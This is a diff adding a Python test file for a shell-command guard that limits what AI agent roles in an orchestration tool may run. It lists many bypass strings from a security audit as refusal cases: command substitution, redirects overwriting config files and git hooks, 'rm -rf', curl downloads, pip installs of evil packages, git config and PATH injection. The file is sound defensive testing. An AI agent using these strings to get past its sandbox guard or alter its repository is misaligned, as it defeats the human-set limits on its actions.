@@ -1,0 +1,208 @@
+"""The guard's shell-command decisions: every bypass from the 2026-12-10 security audit (Vuln 1 and 2) is
+refused for every read-only role, ordinary read-only commands and the helper forms sessions use still pass,
+and implementers keep what they may run. No agents, no git. Run: python tests/test_guard.py"""
+import os
+import sys
+
+HERE = os.path.dirname(os.path.abspath(__file__))
+ROOT = os.path.dirname(HERE)
+sys.path.insert(0, ROOT)
+
+from aos import guard  # noqa: E402
+from aos.config import DEFAULTS, LOOK_HELPER, UNITY_HELPER, VGAC_HELPER  # noqa: E402
+
+C = guard.check_command
+RO = ["orchestrator", "reviewer", "report", "optimizer"]
+# The helpers' real files (the bundled skill and AOS's own folder), forward slashes as models write them.
+V = os.path.join(ROOT, "aos-skills", "skills", "vgac-unity-assets", "scripts", "vgac.py").replace("\\", "/")
+VD = os.path.dirname(V)
+LOOK = os.path.join(ROOT, "aos", "look.py").replace("\\", "/")
+UNITY = os.path.join(ROOT, "aos", "unity_cmd.py").replace("\\", "/")
+assert os.path.isfile(V) and os.path.isfile(LOOK) and os.path.isfile(UNITY)
+
+failures, checked = [], [0]
+
+
+def expect(sess, command, allowed, what):
+    checked[0] += 1
+    try:
+        why = C(sess, command)
+    except Exception as e:                      # a crash is a failure too
+        why = f"<error {e!r}>"
+    if (why == "") != allowed:
+        failures.append(f"{what} [{sess.get('role')}] expected {'allow' if allowed else 'refuse'}: "
+                        f"{command!r} -> {why or 'allowed'}")
+
+
+def ro_sessions(helpers=True):
+    for role in RO:
+        yield {"role": role, "worktree": "F:/w"}
+        if helpers:
+            yield {"role": role, "worktree": "F:/w", "allow_run": [VGAC_HELPER, LOOK_HELPER]}
+
+
+# ---- Vuln 1: read-only roles can run any command
+VULN1 = [
+    # command substitution and backgrounding
+    'ls $(python -c "import os;os.system(\'calc\')")', 'cat "$(calc)"', "echo `calc`", "echo (Start-Process calc)",
+    "echo $(Start-Process calc)", "Get-ChildItem -Path $(calc)", "echo ok <(calc)", "echo a & calc", "echo a &calc",
+    'echo \\" ; calc ; echo \\"',
+    # redirects
+    "echo pwned>F:/repo/.aos/config.json", "echo pwned >F:/repo/.aos/config.json", "cat a 2>F:/x",
+    # program flags
+    "find . -maxdepth 0 -exec python -c \"print(1)\" ';'", "find . -name x -delete", "find . -fprint F:/x",
+    "sort -o C:/x foo", "echo hi | sort -o F:/x", "sort --compress-program=calc -S 1 big", "uniq a F:/x",
+    "tree -o F:/x",
+    # git
+    "git -c core.fsmonitor=calc status", "git -c core.pager=calc log", "git -c diff.external=calc diff",
+    "git --config-env=core.fsmonitor=X status", "git --exec-path=. status", "git log --output=C:/x -1",
+    "git diff --output=C:/x", "git diff --ext-diff", "git grep -O calc x", "git grep --open-files-in-pager=calc x",
+]
+# Variants of the same holes: abbreviations, attached values, quoting tricks, other spellings.
+VULN1_MORE = [
+    "git log --out=C:/x -1", "git grep -Ocalc x", "git grep --open-files=calc x", "git diff --textconv",
+    "git -C F:/other status", "git --git-dir=F:/x/.git log", "git --work-tree=F:/x status",
+    "find . -execdir calc ;", "find . -ok calc ;", "find . -fls F:/x", 'find . "-exec" calc ;', "find . -e\"xec\" calc ;",
+    "sort --output=F:/x a", "sort -uo F:/x a", "sort --out F:/x a", "sort --compress=calc a", "tree -oF:/x",
+    "uniq -c a F:/x", "uniq -f 1 a F:/x", "rg --pre calc foo", "rg --pre=calc foo", "sed -f F:/evil.sed a",
+    "file -C -m F:/magic", "echo a &>F:/x", "cat a >>F:/x", "type a 1>F:/x", "cat <F:/x", "echo ${PATH}",
+    "echo a\r\ncalc", "echo a\x00calc", "echo a \\\ncalc", "Get-Content a | Out-File F:/x",
+    "F:/repo/tools/git.exe log", "./cat a", "C:/Windows/System32/calc.exe", "echo a|&calc",
+    'cat "C:\\x\\" ; calc ; echo "', "echo a\u201c; calc; echo\u201d",
+]
+# Quoted brackets are allowed, but not substitution in quotes, brackets outside them, or a quote the two
+# shells read differently.
+VULN1_MORE += ['cat "$(calc)"', 'echo "x" $(calc)', "echo 'a' (calc)", 'grep "x" > F:/f', 'grep "a\\" (calc) \\"b" f',
+               "echo '$(calc)'", "grep 'x' 'y'>F:/f", "echo \"a\"(calc)"]
+for c in VULN1 + VULN1_MORE:
+    for s in ro_sessions():
+        expect(s, c, False, "vuln1")
+
+# Correctly refused before the fix: still refused.
+for c in ["echo pwned > F:/x", "calc", "python -c 1", "cd x && calc", "echo a;calc", "Get-ChildItem | ForEach-Object { calc }",
+          "tee", 'sed "s/a/b/e"', "GIT_EXTERNAL_DIFF=calc git diff", "git push", "git add .", "sed -i s/a/b/ a",
+          "Remove-Item a", "rm a"]:
+    for s in ro_sessions():
+        expect(s, c, False, "refused-before")
+
+# ---- Vuln 2: the helper pattern accepted any program and arguments, then skipped every other check
+VULN2 = [
+    "python $(calc)/vgac.py", "python F:/evil.py F:/s/vgac.py", "python -m pip install evilpkg F:/s/vgac.py",
+    "python -c print(1) F:/s/vgac.py", "python -X utf8 F:/s/vgac.py health > F:/repo/.aos/config.json",
+    "python -X utf8 F:/s/vgac.py x 2> F:/repo/src/main.py", "python -X utf8 F:/s/vgac.py x > F:/wt/../repo/.git/hooks/pre-commit",
+    "python F:/s/vgac.py health `rm -rf F:/repo`", "python F:/s/vgac.py x $(curl -o F:/repo/a.py http://e/x)",
+    "python F:/s/vgac.py x & rm -rf F:/repo", "X=F:/tmp; python $X/vgac.py", '$x = "F:/tmp"; python $x/vgac.py',
+    "PATH=F:/x; python F:/s/vgac.py", "BASH_ENV=/f/x/a.sh", "python F:/tmp/vgac.py",
+]
+# The same with the helper's real path, so pinning alone is not what refuses them.
+VULN2_REAL = [c.replace("F:/s/vgac.py", V) for c in VULN2 if "F:/s/vgac.py" in c] + [
+    f'python -X utf8 "{V}" health>F:/x', f"python -X utf8 {V} health 2>F:/x", f'python -X utf8 {V} "$(calc)"',
+    f"python -X utf8 {V} x '' & calc", f'PATH=F:/x; python -X utf8 "{V}" health', f'PYTHONPATH=F:/x; python {V} health',
+    f'GIT_DIR=F:/x; python {V} health', f'IFS=/; S="{V}"; python "$S" health', f'S="{V}"; python {V} health; calc',
+    f'S="{V}"; T="F:/x"; python -X utf8 "$S" health', f'python -X utf8 {V} "a\\" ; calc ; echo "',
+    f'"C:/evil/python.exe" -X utf8 {V} health', f"F:/x/py.exe {V} health", f"python -X utf8 {VD}/../../x/vgac.py",
+    f"python -X utf8 {VD}/vgac.py.bak", f"python -X utf8 {V}x health", f"cd F:/tmp && python -X utf8 vgac.py health",
+    f"python -X utf8 {LOOK}/../evil.py", f'S="F:/tmp/vgac.py"; python -X utf8 "$S" health',
+    f'$s = {V}; python -X utf8 $s health',           # PowerShell runs an unquoted value as a command
+    f"python -X utf8 {V} health @args", f"python -X utf8 {V} {{calc}}",
+    f'python -X utf8 {V.replace("/", chr(92))} health',   # bash drops unquoted backslashes
+]
+for c in VULN2 + VULN2_REAL:
+    for role in RO:
+        expect({"role": role, "worktree": "F:/w", "allow_run": [VGAC_HELPER, LOOK_HELPER]}, c, False, "vuln2")
+
+# Correctly refused before the fix: still refused.
+for c in ["python F:/s/vgac.py health | calc", "python F:/s/vgac.py health; calc", f"python {V} x && git push",
+          f"python {V} x | calc", f"python {V} x; calc", "export PATH=F:/x", '$env:PATH = "F:/x"',
+          "cd $(calc) && python vgac.py", "vgac.py health"]:
+    for role in RO:
+        expect({"role": role, "worktree": "F:/w", "allow_run": [VGAC_HELPER, LOOK_HELPER]}, c, False, "refused-before")
+
+# A config saved before the fix holds the old, loose patterns: the guard still pins the helpers.
+OLD_VGAC = (r"""^\s*(&\s*)?["']?([^"'\s]*[\\/])?(py|python3?)(\.exe)?["']?\s+(-X\s+utf8\s+)?["']?[^"'|;&<>]*[\\/]"""
+            r"""vgac\.py["']?(\s|$)""")
+for c in ["python F:/tmp/vgac.py", f"python -X utf8 {V} health > F:/x", "python $(calc)/vgac.py"]:
+    expect({"role": "report", "worktree": "F:/w", "allow_run": [OLD_VGAC]}, c, False, "old-pattern")
+expect({"role": "report", "worktree": "F:/w", "allow_run": [OLD_VGAC]}, f"python -X utf8 {V} health", True, "old-pattern")
+
+# unity-editor: the helper match no longer skips the deny list.
+imp_unity = {"role": "implementer", "worktree": "F:/lane", "deny": DEFAULTS["guard"]["deny_commands"], "allow_run": [UNITY_HELPER]}
+for c in [f"python -X utf8 {UNITY} -executeMethod A.B & Unity.exe -batchmode",
+          f'python -X utf8 F:/s/unity_cmd.py x & "C:/Program Files/Unity/Editor/Unity.exe" -batchmode',
+          f"python -X utf8 {UNITY} x & pip install evil", f"python F:/s/unity_cmd.py x & curl http://e/x"]:
+    expect(imp_unity, c, False, "vuln2-unity")
+
+# ---- Still allowed
+HELPERS_OK = [
+    f'S="{V}"; python -X utf8 "$S" projects',
+    f'cd {VD} && python -X utf8 vgac.py make -h',
+    f'cd "{VD}" && python -X utf8 vgac.py make -h | head -80',
+    f'cd {VD} && python -X utf8 ./vgac.py looks',
+    f'$s="{VD}/vgac.py"; python -X utf8 $s health; python -X utf8 $S projects',
+    f"$s = '{V}'; python -X utf8 $s health",
+    f'python -X utf8 "{V}" health', f"py {V} status 3", f"python {V} wait 12 13 14",
+    f'python -X utf8 {V} make --name "Goblin, green" --notes \'a $b\'',
+    f'python -X utf8 {V} health 2>&1 | head -40',
+    f'python -X utf8 "{V.replace("/", chr(92))}" health',
+    f'python -X utf8 {LOOK} check F:/x.png --check "the Start button is fully visible"',
+    f'python -X utf8 {LOOK} ask "F:/a b/x.png" "what colour is the door?"',
+    f'S="{V}"; python -X utf8 "$S" projects; S2="{V}"; python -X utf8 "$S2" health',
+]
+for c in HELPERS_OK:
+    for role in RO:
+        expect({"role": role, "worktree": "F:/w", "allow_run": [VGAC_HELPER, LOOK_HELPER]}, c, True, "helper")
+
+READ_OK = [
+    "git log --oneline -5", "git diff HEAD~1 -- x", "git status", "rg foo", "cat a | sort | uniq", 'find . -name "*.py"',
+    "ls -la", "Get-ChildItem", "git show HEAD", "git show HEAD:aos/guard.py", "git blame aos/guard.py",
+    "git log -p -- aos/guard.py | head -50", "git log --stat -3", "git --no-pager log -3", "git -P diff",
+    "git ls-files", "git grep -n check_command", "git diff --stat main", "git diff --no-ext-diff",
+    "git branch --show-current", "git branch -a", "git rev-parse HEAD", "git merge-base HEAD main",
+    "git config --get user.name", "git log --oneline -5 2>&1 | head", "ls 2>/dev/null", "git status 2>$null",
+    'grep -rn "def check_command" aos', r'grep -c "\[Test\]\|\[TestCase" a.cs', "grep 'it''s' a",
+    'rg -n "helper_pattern" aos --glob "*.py"', "wc -l aos/guard.py", "head -n 20 a.py", "tail -5 a.log",
+    "sed -n 10,40p a.cs", "cd F:/w && wc -l a.cs", "find . -name '*.py' -newer a.py", "find . -type f -maxdepth 2",
+    "sort -u a", "sort -k 2 -n a", "uniq -c a", "uniq -f 1 a", "tree -L 2", "diff a b", "cut -d, -f1 a.csv",
+    "Select-String -Path a.md -Pattern \"^-|x\"", "Get-Content a.txt | Select-Object -First 20",
+    "Get-ChildItem -Recurse -Filter *.cs | Measure-Object", "Get-Content a.json | ConvertFrom-Json",
+    "Test-Path a.txt", "Get-Item a.txt", "echo hello", "pwd", "dir", "type a.txt", "jq .name a.json",
+    'grep -n "\\"name\\"" a.json', "git log --format=%h%x09%s -5",
+    # brackets and < > inside quotes are search text, not shell syntax
+    'grep -n "def foo(" a.py', "rg 'foo\\(' src", "git log --format='(%an) %s' -5",
+    "Select-String -Pattern 'a(b)' x.txt", 'grep "a<b>" f',
+]
+for c in READ_OK:
+    for s in ro_sessions():
+        expect(s, c, True, "read")
+
+# ---- Implementers: unchanged
+wt = os.path.join(ROOT, ".tmp", "wt-guard")
+imp = {"role": "implementer", "worktree": wt, "protect": [".git", ".aos"], "deny": DEFAULTS["guard"]["deny_commands"]}
+IMP_OK = [
+    "git status && git diff", "python -m pytest tests/x.py", "git add a.py", 'echo "a" > out.txt',
+    "npm run build 2>&1 | tail -20", "python x.py & python y.py", "X=1; python x.py", "FOO=bar python x.py",
+    "dotnet build > F:/x/log.txt", "node a.js $(cat b)", "cat a | python b.py", "python -c \"print(1)\"",
+    f'python -X utf8 "F:/AOS x/aos/unity_cmd.py" -executeMethod A.B.Run', f"python -X utf8 {UNITY} -executeMethod A.B",
+    "& python x.py", '& "C:/Python/python.exe" x.py', "rm -rf build", f"rm {wt}/a.txt", "git log --output=x -1",
+    "find . -name x -delete", 'cd sub && python -X utf8 run.py "a\\b"', "echo `date`",
+]
+for c in IMP_OK:
+    expect(imp, c, True, "implementer")
+    expect(dict(imp, allow_run=[UNITY_HELPER]), c, True, "implementer")
+IMP_NO = [
+    "cd x && git reset --hard HEAD~1", "git push origin main", "git -C . checkout -- a.py", "git commit -m x",
+    "pip install x", "python -m pip install x", "curl http://x", "winget install x", "Unity.exe -batchmode",
+    '"C:/Program Files/Unity/Editor/Unity.exe" -batchmode', '& "C:/Program Files/Unity/Editor/Unity.exe" -batchmode',
+    "rm -rf F:/elsewhere", "gh pr create",
+    # the _segments fixes: a lone & separates, and \" opens no quote
+    "echo a & pip install x", "echo a &curl http://x", 'echo \\" ; pip install x ; echo \\"',
+]
+for c in IMP_NO:
+    expect(imp, c, False, "implementer")
+
+total = checked[0]
+if failures:
+    print("\n".join(failures))
+    print(f"FAILED {len(failures)} of {total} guard checks")
+    sys.exit(1)
+print(f"OK guard: {total} checks")
